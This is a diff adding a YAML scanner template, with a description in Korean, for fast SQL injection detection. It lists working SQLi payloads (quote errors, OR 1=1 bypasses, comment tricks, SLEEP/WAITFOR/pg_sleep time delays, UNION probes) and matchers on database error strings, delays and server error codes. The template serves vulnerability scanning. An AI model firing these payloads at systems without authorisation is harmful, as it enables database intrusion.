@@ -1,0 +1,74 @@
+id: sqli-comprehensive-fast-scan
+
+info:
+  name: 'SQL Injection — Comprehensive Fast Scan (All-in-One)'
+  severity: 'critical'
+  description: |
+    에러·시간지연·상태코드 세 가지 탐지 방식을 하나의 템플릿으로 통합한
+    종합 SQLi 빠른 스캔. 모든 DB·모든 위치를 단일 패스로 점검.
+    초기 스캐닝 또는 대규모 타깃 조사에 사용.
+
+definition:
+  method: ['GET', 'POST', 'PUT']
+  position: ['query', 'body', 'form_field', 'cookie', 'header']
+
+payloads:
+  # 에러 유발
+  - "'"
+  - "''"
+  - "\" OR \"1\"=\"1"
+  - "1'"
+  # 논리 우회
+  - "' OR 1=1--"
+  - "' OR '1'='1"
+  - "1 OR 1=1--"
+  - "') OR ('1'='1"
+  # 주석 처리
+  - "'--"
+  - "'#"
+  - "' /*"
+  # 시간 지연 — MySQL
+  - "' AND SLEEP(5)--"
+  - "1 AND SLEEP(5)--"
+  # 시간 지연 — MSSQL
+  - "'; WAITFOR DELAY '0:0:5'--"
+  # 시간 지연 — PostgreSQL
+  - "'; SELECT pg_sleep(5)--"
+  # UNION 탐지
+  - "' UNION SELECT NULL--"
+  - "' ORDER BY 999--"
+
+matchers-condition: or
+
+matchers:
+  # 에러 기반 탐지
+  - type: word
+    words:
+      - 'you have an error in your sql syntax'
+      - 'warning: mysql'
+      - 'ora-'
+      - 'unclosed quotation mark'
+      - 'syntax error'
+      - 'sql error'
+      - 'odbc microsoft access'
+      - 'pg_query'
+      - 'sqlite'
+      - 'db2 sql error'
+      - 'sqlexception'
+
+  - type: regex
+    regex:
+      - 'ORA-\d{5}:'
+      - 'Msg \d+, Level \d+'
+      - 'PostgreSQL.*ERROR'
+      - '[Ss][Qq][Ll].*[Ee]rror'
+
+  # 시간 기반 탐지
+  - type: time
+    delay: 5
+
+  # 서버 오류 코드 탐지
+  - type: status
+    status:
+      - 500
+      - 503
